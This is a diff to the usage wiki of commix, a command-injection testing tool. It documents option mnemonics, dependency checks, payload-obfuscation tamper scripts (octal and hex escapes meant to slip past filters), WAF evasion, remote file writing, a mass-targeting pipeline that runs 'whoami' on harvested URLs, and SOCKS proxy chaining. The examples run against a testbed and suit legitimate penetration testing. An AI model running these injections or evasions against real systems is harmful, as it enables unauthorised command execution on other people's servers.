+**PoC:** with the point already known from an earlier session, the resumed result is confirmed without repeating the full technique sweep:
 ```text
 Resumed the following injection point(s) from stored session:
 Parameter: addr (GET)
@@ -4307,6 +4526,69 @@ Parameter: addr (GET)
 # Miscellaneous options
 
 The miscellaneous options in commix provide additional control over the tool’s behavior and environment. They include settings for dependency management, output formatting, user interface modes, environment simulation, and operational controls such as logging and data management. These options enhance flexibility and usability, allowing users to tailor commix to different testing scenarios, environments, and user preferences beyond core injection functionalities.
+
+### Use short mnemonics for options
+Option: `-z MNEMONICS`
+
+This option takes a comma separated list of mnemonics, each one standing for an option named by as
+much of its name as it takes to tell it apart from every other. `-z "flu,bat,tec=rt"` therefore says
+what `--flush-session --batch --technique="rt"` says. A mnemonic that names an option taking a value
+carries it after an `=`; one that names a switch stands alone.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" -z "flu,bat,tec=rt"
+```
+
+A mnemonic that could be read as more than one option is read as the shortest of them, and commix
+says which the others were, so a mnemonic meant for one of those can be lengthened until it names it
+alone. A mnemonic spelled out in full always means that option, even where it is the prefix of
+longer ones - `-z "skip"` is `--skip`, never `--skip-calc`.
+
+```
+[07:26:22] [warning] The mnemonic 'sk' names '--skip-heuristics', '--skip-urlencode', '--skip-xmlencode', '--skip', '--skip-technique', '--skip-calc', '--skip-subst', '--skip-empty', '--skip-static', '--skip-waf', and is read as '--skip'.
+```
+
+> [!NOTE]
+> - A mnemonic naming no option at all ends the run rather than being passed over, as does one that
+leaves out the value its option is given.
+> - Commas separate one mnemonic from the next, so a value that contains one - a list of tamper
+scripts, say - is given to its option spelled out instead.
+> - What `-z` sets counts as the command line having spoken, so it overrides a profile loaded with
+[`-c`](https://github.com/commixproject/commix/wiki/Usage#load-options-from-a-configuration-ini-file) in
+the same way a spelled-out option does, and is not itself written to one by `--save`.
+
+### Check for missing third-party dependencies
+Switch: `--dependencies`
+
+This switch reports every third-party library and tool commix can make use of, saying which of them
+this host already has, and ends the run. Only `sqlite3` is needed by every run; each of the others
+is named beside the option that needs it, so an absent one costs that option alone.
+
+```bash
+python commix.py --dependencies
+```
+
+```
+[07:26:18] [info] Checking for third-party dependencies.
+Third-party dependencies
+========================
+
+    Name                   Installed   Description
+    ----                   ---------   -----------
+    sqlite3                yes         Storing the injection points and commands of previous runs.
+    readline               yes         TAB completion and command history in the shells.
+    yaml                   yes         Reading an OpenAPI description written in YAML ('--openapi').
+    git                    yes         Updating to the latest revision ('--update').
+    metasploit-framework   no          Handing a session over to Metasploit ('--msf-path').
+
+[07:26:18] [warning] Missing third-party dependency: 'metasploit-framework'.
+```
+
+> [!NOTE]
+> - The `readline` row is named after whichever of `readline`, `gnureadline` and `pyreadline` is
+providing TAB completion, and after the one this platform would install where none of them is.
+> - To run anyway with a dependency missing, see
+[`--ignore-dependencies`](https://github.com/commixproject/commix/wiki/Usage#ignore-all-required-third-party-dependencies).
 
 ### Ignore all required third-party dependencies
 Switch: `--ignore-dependencies`
@@ -4348,6 +4630,7 @@ column below records those restrictions.
 | `phpnoletters` | PHP code injection only | Runs the payload with no ASCII letter in it, reaching PHP's own execution functions through a name built from octal escapes ("\143\141\154\154..."), for a filter that rejects any letter outright. |
 | `phpserverheaders` | PHP code injection only, not time-related | Moves the function and the command out of the payload and into HTTP headers it reads back through `$_SERVER`. |
 | `printf2echo` | POSIX shell, not eval | Replaces the printf-based ASCII to Decimal `printf "%d" "'$char'"` with `echo -n $char | od -An -tuC | xargs`. |
+| `printfoctal` | POSIX shell, not eval | Rewrites the command names and paths in a given payload as a command substitution of `printf`'s own octal escapes (`$(printf '\143\141\164')`), needing nothing beyond a strict POSIX shell - unlike `ansiquote`/`ansiquoteoctal`, it works against `dash` too, not only `bash`/`ksh`/`zsh`. |
 | `pyhexname` | Python code injection only | Runs the command through a Python module and function named in hex ("\x6f\x73", "\x70\x6f\x70\x65\x6e"). |
 | `randomcase` | POSIX shell | Replaces each character in a user-supplied OS command with a random case. |
 | `rev` | POSIX shell | Reverses (characterwise) the user-supplied operating system commands in a given payload. |
@@ -4406,6 +4689,15 @@ This option displays a list of tamper scripts included with commix. These script
 python commix.py --list-tampers
 ```
 
+**PoC:** the first few of the thirty-eight, each with what it does to a payload:
+```text
+[info] Listing available tamper scripts.
+ansiquote.py - Rewrites the command names and paths in a given payload as ANSI-C quoted hex ($'\x63\x61\x74').
+ansiquoteoctal.py - Rewrites the command names and paths in a given payload as ANSI-C quoted octal ($'\143\141\164').
+backslashes.py - Adds back slashes (\) between the characters in a given payload.
+backticks.py - Uses backticks (`) instead of "$()" for command substitution in a given payload.
+```
+
 ### Alert on successful injection detection
 Option: `--alert=ALERT`
 
@@ -4415,7 +4707,7 @@ This option executes the specified host operating system command(s) immediately 
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --alert="sh sample.sh"
 ```
 
-**PoC (verified against `http://localhost:8081`, `sample.sh` a one-line local script that appends to a log file):** the command runs on the machine commix is running on, immediately once the point is confirmed - not on the target:
+**PoC (`sample.sh` a one-line local script that appends to a log file):** the command runs on the machine commix is running on, immediately once the point is confirmed - not on the target:
 ```text
 [info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
 [info] Executing alerting shell command(s) 'sh /tmp/commix_alert_test/sample.sh'.
@@ -4434,7 +4726,7 @@ This option disables logging output to files, displaying all results exclusively
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --no-logging
 ```
 
-**PoC (verified against `http://localhost:8081`):** the closing `"Fetched data logged to text files under '...'"` line - printed at the end of every other run in this file - never appears with this switch on:
+**PoC:** the closing `"Fetched data logged to text files under '...'"` line - printed at the end of every other run in this file - never appears with this switch on:
 ```text
 [info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
 [info] Re-run with the '--os-shell' switch to access a command shell.
@@ -4459,7 +4751,7 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 --file-write="local.txt" --file-dest="/tmp/remote.txt" --cleanup
 ```
 
-**PoC (verified against `http://localhost:8081`):** the file is written, confirmed, then removed - and independently checking the container afterwards shows it is actually gone, not just reported as gone:
+**PoC:** the file is written, confirmed, then removed - and independently checking the container afterwards shows it is actually gone, not just reported as gone:
 ```text
 [info] Attempting to write the contents of file '/tmp/cleanup_test.txt' to the remote directory '/tmp/commix_cleanup_poc.txt'.
 [info] The file has been successfully created in remote directory: '/tmp/commix_cleanup_poc.txt'.
@@ -4476,6 +4768,12 @@ This switch doubles the delay, the retries and the timeout the run works with, w
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --unstable
 ```
 
+**PoC (with `-v1`):** what the switch settled, and what it left alone because the run had already
+been given it:
+```text
+[debug] Doubling what an unstable connection needs more of, except where it was given: '--time-sec=10', '--retries=6', '--timeout=60'.
+```
+
 ### Skip heuristic WAF/IPS detection
 Switch: `--skip-waf`
 
@@ -4489,7 +4787,7 @@ Should everything still be blocked, the evasion is stepped up to a heavier set -
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --skip-waf
 ```
 
-**PoC (verified against `http://localhost:8081`):** the `"Checking whether some kind of WAF/IPS is protecting the target."` line - present on every other run in this file - is skipped entirely, and detection goes straight ahead:
+**PoC:** the `"Checking whether some kind of WAF/IPS is protecting the target."` line - present on every other run in this file - is skipped entirely, and detection goes straight ahead:
 ```text
 [info] Testing connection to the target URL.
 [info] Setting GET parameter 'addr' for tests.
@@ -4523,7 +4821,7 @@ This option disables colored output in the console, producing plain text instead
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --disable-coloring
 ```
 
-**PoC (verified against `http://localhost:8081`):** every other run captured in this file carries ANSI colour codes in its log lines (`\x1b[94m`, `\x1b[32m`, and so on); with this switch the same lines come out as plain text:
+**PoC:** every other run captured in this file carries ANSI colour codes in its log lines (`\x1b[94m`, `\x1b[32m`, and so on); with this switch the same lines come out as plain text:
 ```text
 [09:14:52] [info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
 [09:14:52] [info] Fetched data logged to text files under '.../.output/localhost_8081/logs.txt'.
@@ -4553,9 +4851,34 @@ Commix will parse each line of input as a potential target, applying its injecti
 echo "www.target.com" | waybackurls | grep vuln.php | python commix.py --data="addr=1" --os-cmd="whoami" --batch
 ```
 
+### What a run exits with
+
+A run says how it ended in its exit status, so a script gating on commix needs nothing parsed to
+know what happened.
+
+| Code | |
+|---|---|
+| `0` | An injection point was found. |
+| `1` | The run ended on an error - the target could not be reached, an option would not hold, something went wrong on the way. |
+| `2` | The run tested everything it was asked to and found nothing. |
+
+`1` and `2` are kept apart because a target that came back clean and a scan that never got to look
+are not the same answer, and a pipeline that treats them alike reports the second as the first.
+What went wrong in the `1` case is in `errors` in the
+[JSON report](https://github.com/commixproject/commix/wiki/Usage#store-run-results-to-a-json-file).
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --batch
+case $? in
+  0) echo "vulnerable" ;;
+  2) echo "clean" ;;
+  *) echo "the scan did not run - see the report" ;;
+esac
+```
+
 ### Using `SOCKS` proxies
 
-Commix supports proxy usage via the `--proxy` option, but this is limited to `HTTP` and `HTTPS` proxies only. This limitation means that `SOCKS4` or `SOCKS5` proxies are **not supported natively**. 
+A single `SOCKS` proxy needs nothing but [`--proxy`](https://github.com/commixproject/commix/wiki/Usage#route-all-traffic-through-a-specified-proxy): `--proxy="socks5://127.0.0.1:1080"` puts it under every request the run makes. ProxyChains is for what that option cannot do - **chaining** several of them.
 
 ProxyChains is a powerful tool that enables transparent routing of all TCP traffic through one or more `SOCKS` proxies, such as a remote VPS `SOCKS` tunnel. It supports multi-hop `SOCKS` proxy chaining (e.g., Tor → SSH Tunnel → VPS), providing enhanced anonymity and routing flexibility. This makes it ideal for applications like commix, which do not natively support `SOCKS` proxies, allowing them to benefit from `SOCKS`-based tunneling **without requiring any internal configuration changes**.
 
@@ -4575,15 +4898,15 @@ proxychains python commix.py --url="http://commix-testbed/scenarios/regular/GET/
 
 ### Bridging `SOCKS` with `HTTP` proxy for traffic inspection
 
-If you want to inspect or manipulate commix traffic in Burp Suite but your network only provides access to a `SOCKS` proxy, you’ll need to set up a local `HTTP` proxy endpoint that forwards traffic through the `SOCKS` proxy. This acts as a "bridge" converting `SOCKS`-level traffic (which commix doesn’t natively support) into an `HTTP` proxy interface that commix can interact with.
+Reading the traffic in Burp Suite and leaving the network over a `SOCKS` proxy are two separate steps, and commix only needs to know about the first. Point [`--proxy`](https://github.com/commixproject/commix/wiki/Usage#route-all-traffic-through-a-specified-proxy) at Burp, and give Burp the `SOCKS` proxy as its own upstream (*Settings → Network → Connections → SOCKS proxy*): every request is then readable on the way through and still leaves over `SOCKS`.
 
-Tools like [redsocks](https://github.com/darkk/redsocks) or `proxychains` + Burp Suite listener can handle this bridging. Configure commix to use the local `HTTP` proxy via the `--proxy` option. Once the `SOCKS-to-HTTP` bridge is live (e.g., on `127.0.0.1:8080`), you can instruct commix to route its traffic through it like so.
+Where Burp is not in play and something else has to do the forwarding, a tool such as [redsocks](https://github.com/darkk/redsocks) can stand a local `HTTP` endpoint in front of the `SOCKS` proxy, and commix is pointed at that instead.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --proxy="http://127.0.0.1:8080"
 ```
 
-> This allows commix to function as if it’s using a regular `HTTP` proxy, while the traffic is actually being tunneled over `SOCKS`.
+> Either way commix is given one `HTTP` proxy to talk to, while what happens past it - inspection, a `SOCKS` hop, or both - is settled outside the run.
 
 ---
 
